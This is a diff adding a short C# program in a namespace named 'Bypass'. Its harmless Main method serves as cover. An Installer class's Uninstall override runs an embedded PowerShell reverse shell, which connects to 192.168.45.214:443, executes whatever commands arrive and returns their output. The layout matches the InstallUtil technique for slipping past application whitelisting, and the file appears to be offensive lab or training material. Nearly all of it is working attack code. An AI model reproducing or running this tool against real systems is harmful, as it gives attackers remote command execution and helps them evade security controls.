@@ -1,0 +1,51 @@
+﻿using System;
+using System.Management.Automation;
+using System.Management.Automation.Runspaces;
+using System.Configuration.Install;
+
+namespace Bypass
+{
+    class Program
+    {
+        static void Main(string[] args)
+        {
+            Console.WriteLine("Hello from main");
+        }
+    }
+    [System.ComponentModel.RunInstaller(true)]
+    public class Sample : Installer
+    {
+        public override void Uninstall(System.Collections.IDictionary savedState)
+        {
+            string rev = @"$client = New-Object System.Net.Sockets.TCPClient('192.168.45.214',443);
+                                    $stream = $client.GetStream();
+                                    [byte[]]$bytes = 0..65535|%{0};
+                                    while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0)
+                                    {
+	                                    $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);
+	                                    try
+	                                    {	
+		                                    $sendback = (iex $data 2>&1 | Out-String );
+		                                    $sendback2  = $sendback + 'PS ' + (pwd).Path + '> ';
+	                                    }
+	                                    catch
+	                                    {
+		                                    $error[0].ToString() + $error[0].InvocationInfo.PositionMessage;
+		                                    $sendback2  =  ""ERROR: "" + $error[0].ToString() + ""`n`n"" + ""PS "" + (pwd).Path + '> ';
+	                                    }	
+	                                    $sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);
+	                                    $stream.Write($sendbyte,0,$sendbyte.Length);
+	                                    $stream.Flush();
+                                    };
+                                    $client.Close();";
+
+            Runspace rs = RunspaceFactory.CreateRunspace();
+            rs.Open();
+            PowerShell ps = PowerShell.Create();
+            ps.Runspace = rs;
+            ps.AddScript(rev);
+            ps.Invoke();
+            rs.Close();
+        }
+    }
+}
